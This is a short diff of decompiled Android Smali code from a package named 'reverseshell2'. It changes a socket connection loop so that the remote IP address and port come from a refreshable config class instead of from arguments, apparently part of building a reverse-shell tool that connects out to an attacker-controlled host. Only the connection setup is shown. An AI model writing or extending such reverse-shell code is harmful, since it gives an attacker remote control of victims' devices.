@@ -190,6 +190,8 @@
     .line 76
     .local v9, "socket":Ljava/net/Socket;
     :goto_0
+    invoke-static {}, Lcom/example/reverseshell2/config;->refresh()V
+
     const/16 v11, 0x15
 
     :try_start_0
@@ -216,9 +218,9 @@
 
     const/4 v13, 0x0
 
-    aget-object v13, p1, v13
+    sget-object v13, Lcom/example/reverseshell2/config;->IP:Ljava/lang/String;
 
-    aget-object v14, p1, v12
+    sget-object v14, Lcom/example/reverseshell2/config;->port:Ljava/lang/String;
 
     invoke-static {v14}, Ljava/lang/Integer;->parseInt(Ljava/lang/String;)I
 
